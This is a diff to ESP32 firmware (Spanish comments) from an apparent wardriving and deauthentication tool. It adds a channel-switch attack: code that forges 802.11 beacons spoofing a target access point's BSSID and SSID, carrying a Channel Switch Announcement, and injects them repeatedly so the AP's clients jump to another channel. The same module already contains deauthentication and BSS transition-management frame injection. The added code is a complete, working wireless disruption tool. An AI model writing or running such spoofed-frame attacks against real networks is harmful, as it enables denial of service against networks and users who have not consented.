@@ -35,6 +35,10 @@ static deauth_cycle_stats_t s_cycle;
 static QueueHandle_t s_btm_queue = NULL;
 static btm_result_t s_btm_result;
 
+/* CSA (802.11h): ver deauth_tx.h. */
+static QueueHandle_t s_csa_queue = NULL;
+static csa_result_t s_csa_result;
+
 /* Resultado de la última ráfaga (consulta diferida por el canal de control). */
 static deauth_result_t s_last_result;
 
@@ -68,6 +72,10 @@ void deauth_tx_init(void)
     s_btm_queue = xQueueCreate(DEAUTH_QUEUE_DEPTH, sizeof(btm_request_t));
     if (s_btm_queue == NULL) {
         ESP_LOGW(TAG, "Sin memoria para la cola BTM");
+    }
+    s_csa_queue = xQueueCreate(DEAUTH_QUEUE_DEPTH, sizeof(csa_request_t));
+    if (s_csa_queue == NULL) {
+        ESP_LOGW(TAG, "Sin memoria para la cola CSA");
     }
 }
 
@@ -402,6 +410,150 @@ void btm_tx_service(void)
         wifi_mgr_resume_connect_after_scan();
     }
 }
+
+/* ---------------- CSA: Channel Switch Announcement (802.11h) --------------- *
+ *
+ * Beacon con el IE 37 (Channel Switch Announcement):
+ *
+ *   [MAC header 24 B][FCS excluido][fixed 12 B][IE 0=SSID][IE 1=Rates]
+ *   [IE 37 = CSA: id, len=3, mode, new_channel, count]
+ *   [IE 3 = DS Parameter: canal actual]
+ *
+ * El driver del C5 acepta beacons (deauth_probe: "beacon":0), y no hace falta
+ * PMF porque los beacons van en claro.
+ */
+
+#define CSA_IE_ID 37
+
+typedef struct __attribute__((packed)) {
+    /* MAC header (24 B) */
+    uint8_t frame_ctrl[2];   /* 0x80 0x00: beacon */
+    uint16_t duration;
+    uint8_t addr1[6];        /* broadcast */
+    uint8_t addr2[6];        /* BSSID (transmisor) */
+    uint8_t addr3[6];        /* BSSID */
+    uint16_t seq_ctrl;
+    /* cuerpo fijo del beacon (12 B) */
+    uint8_t timestamp[8];
+    uint16_t beacon_interval;
+    uint16_t capability;
+    /* IEs */
+    uint8_t ssid_ie_id;      /* 0 */
+    uint8_t ssid_ie_len;
+    uint8_t ssid[32];
+    uint8_t rates_ie_id;     /* 1 */
+    uint8_t rates_ie_len;
+    uint8_t rates[4];
+    uint8_t csa_ie_id;       /* 37 */
+    uint8_t csa_ie_len;      /* 3 */
+    uint8_t csa_mode;        /* 1 = el AP deja de transmitir hasta el switch */
+    uint8_t csa_new_channel;
+    uint8_t csa_count;
+    uint8_t ds_ie_id;        /* 3 */
+    uint8_t ds_ie_len;       /* 1 */
+    uint8_t ds_channel;      /* canal actual */
+} csa_beacon_t;
+
+bool csa_tx_enqueue(const csa_request_t *req)
+{
+    if (s_csa_queue == NULL || req == NULL || req->count == 0) {
+        return false;
+    }
+    return xQueueSend(s_csa_queue, req, 0) == pdTRUE;
+}
+
+bool csa_tx_last_result(csa_result_t *out)
+{
+    if (out == NULL || s_csa_result.seq == 0) {
+        return false;
+    }
+    *out = s_csa_result;
+    return true;
+}
+
+void csa_tx_service(void)
+{
+    if (s_csa_queue == NULL) {
+        return;
+    }
+    csa_request_t req;
+    while (xQueueReceive(s_csa_queue, &req, 0) == pdTRUE) {
+        uint8_t canal_actual = 0;
+        wifi_second_chan_t segundo = WIFI_SECOND_CHAN_NONE;
+        bool asociada = (esp_wifi_get_channel(&canal_actual, &segundo) == ESP_OK);
+
+        /* El beacon debe salir por el canal del AP, no por el nuestro. */
+        wifi_mgr_lock_channel(req.channel);
+
+        csa_beacon_t b = {0};
+        b.frame_ctrl[0] = 0x80;   /* management, beacon */
+        b.frame_ctrl[1] = 0x00;
+        b.duration = 0;
+        memset(b.addr1, 0xFF, 6);
+        memcpy(b.addr2, req.bssid, 6);
+        memcpy(b.addr3, req.bssid, 6);
+        b.seq_ctrl = 0;
+        b.beacon_interval = 0x0064;  /* 100 TU = 102,4 ms, el valor típico */
+        b.capability = 0x0411;       /* ESS | Privacy | ShortPreamble */
+
+        uint8_t slen = req.ssid_len;
+        if (slen > sizeof(b.ssid)) {
+            slen = sizeof(b.ssid);
+        }
+        b.ssid_ie_id = 0;
+        b.ssid_ie_len = slen;
+        memcpy(b.ssid, req.ssid, slen);
+
+        b.rates_ie_id = 1;
+        b.rates_ie_len = 4;
+        static const uint8_t krates[4] = {0x82, 0x84, 0x8B, 0x96};
+        memcpy(b.rates, krates, 4);
+
+        b.csa_ie_id = CSA_IE_ID;
+        b.csa_ie_len = 3;
+        b.csa_mode = 1;
+        b.csa_new_channel = req.new_channel;
+        b.csa_count = 3;   /* cambia tras 3 beacons */
+
+        b.ds_ie_id = 3;
+        b.ds_ie_len = 1;
+        b.ds_channel = req.channel;
+
+        /* Longitud real: cabecera + 12 fijos + SSID + rates + CSA + DS. */
+        size_t len = 2 + 2 + 6 + 6 + 6 + 2 + 12 +
+                     (2 + slen) + (2 + 4) + (2 + 3) + (2 + 1);
+
+        uint32_t enviadas = 0;
+        int32_t ultimo_err = 0;
+        for (uint8_t i = 0; i < req.count; i++) {
+            esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, &b, len, false);
+            if (e == ESP_OK) {
+                enviadas++;
+            } else {
+                ultimo_err = (int32_t)e;
+            }
+            vTaskDelay(pdMS_TO_TICKS(100));  /* ~1 beacon cada 100 ms */
+        }
+
+        s_csa_result.seq++;
+        s_csa_result.frames = enviadas;
+        s_csa_result.requested = req.count;
+        s_csa_result.last_err = ultimo_err;
+        s_csa_result.new_channel = req.new_channel;
+
+        ESP_LOGW(TAG, "CSA enviado: %u/%u beacons (ch %u -> %u, err %d)",
+                 (unsigned)enviadas, (unsigned)req.count,
+                 (unsigned)req.channel, (unsigned)req.new_channel,
+                 (int)ultimo_err);
+
+        wifi_mgr_unlock_channel();
+        if (asociada && canal_actual >= 1) {
+            esp_wifi_set_channel(canal_actual, segundo);
+        }
+        wifi_mgr_resume_connect_after_scan();
+    }
+}
+
 #else /* !CONFIG_WARDRIVE_DEAUTH_ENABLE: stubs inertes */
 
 #include <string.h>
@@ -426,5 +578,8 @@ bool deauth_tx_last_probe(deauth_probe_t *out) { (void)out; return false; }
 bool btm_tx_enqueue(const btm_request_t *req) { (void)req; return false; }
 bool btm_tx_last_result(btm_result_t *out) { (void)out; return false; }
 void btm_tx_service(void) {}
+bool csa_tx_enqueue(const csa_request_t *req) { (void)req; return false; }
+bool csa_tx_last_result(csa_result_t *out) { (void)out; return false; }
+void csa_tx_service(void) {}
 
 #endif /* CONFIG_WARDRIVE_DEAUTH_ENABLE */
